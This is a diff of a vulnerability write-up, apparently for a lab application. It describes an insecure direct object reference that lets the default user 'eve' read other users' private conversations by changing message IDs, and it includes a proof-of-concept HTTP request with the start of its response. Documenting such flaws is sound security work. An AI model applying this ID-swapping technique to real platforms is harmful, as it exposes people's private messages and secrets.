@@ -8,13 +8,13 @@
 | Impact | Read every private conversation on the platform. The seed data includes a discount code, a door code and an internal ticket number |
 
 ## How to find it
-1. Log in as `eve` and message anyone. The URL becomes `/messages/4` (or similar).
+1. As `eve` (the default user), message anyone. The URL becomes `/messages/4` (or similar).
 2. Change it to `/messages/1`, `/messages/2`, `/messages/3`. The page even shows "You aren't in this conversation", but the server still sends the messages.
 
 ## Proof
 ```http
 GET /api/conversations/2/messages HTTP/1.1
-Cookie: sb_session=<eve's token>
+Cookie: sb_session=<eve's sb_session cookie, or none: eve is the default>
 
 HTTP/1.1 200 OK
 {"id":2,"participants":[{"username":"sam"},{"username":"ava"}],
